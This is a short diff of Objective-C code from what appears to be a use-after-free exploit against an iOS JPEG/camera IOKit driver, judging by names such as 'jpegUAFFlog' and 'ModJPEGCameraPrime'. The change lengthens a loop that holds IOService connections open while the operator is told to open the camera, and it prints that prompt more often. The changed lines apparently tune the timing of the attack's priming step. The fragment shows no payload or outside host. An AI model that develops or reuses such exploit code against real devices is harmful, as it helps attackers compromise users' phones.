@@ -3136,7 +3136,7 @@ NSString *ModJPEGCameraPrime(void) {
     jpegUAFFlog(@">>> HOLDING - OPEN CAMERA NOW <<<");
     [out appendString:@">>> HOLDING - OPEN CAMERA NOW <<<\n"];
     int held = 0;
-    for (int i = 0; i < 240; i++) {           // ~2 minutes of holding
+    for (int i = 0; i < 1500; i++) {          // ~3 minutes of holding
         io_connect_t hc = 0;
         if (IOServiceOpen(svc, mach_task_self(), 0, &hc) == KERN_SUCCESS && hc) {
             for (int j = 0; j < 3; j++)
@@ -3144,9 +3144,10 @@ NSString *ModJPEGCameraPrime(void) {
                     held++;
             IOServiceClose(hc);
         }
-        if ((i + 1) % 40 == 0) {
-            NSString *l = [NSString stringWithFormat:@"holding: %d held, +%ds",
-                           held, (i + 1) / 20];
+        // repeat the marker often so it is unmissable in the stream
+        if ((i + 1) % 25 == 0) {
+            NSString *l = [NSString stringWithFormat:
+                           @">>> HOLDING - OPEN CAMERA NOW <<<  (%d held)", held];
             jpegUAFFlog(l); [out appendFormat:@"%@\n", l];
         }
         usleep(50000);
